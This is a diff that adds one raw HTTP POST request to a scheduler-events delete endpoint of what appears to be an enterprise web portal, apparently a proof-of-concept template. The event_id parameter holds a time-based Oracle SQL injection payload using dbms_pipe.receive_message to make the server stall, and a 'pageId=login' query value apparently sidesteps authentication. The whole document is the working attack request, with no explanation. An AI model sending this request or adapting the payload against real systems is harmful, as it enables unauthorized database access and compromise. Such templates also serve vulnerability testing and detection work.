@@ -1,0 +1,10 @@
+POST /portal/pt/oacoSchedulerEvents/deleteEvent?pageId=login HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 116
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:127.0) Gecko/20100101 Firefox/127.0
+Accept: */*
+Accept-Encoding: gzip
+Connection: close
+
+event_id=-1'AND 1=dbms_pipe.receive_message('RDS',4)--+#+&startDate=2025-06-27 12:12:12&event_ts=2025-06-27 12:12:12
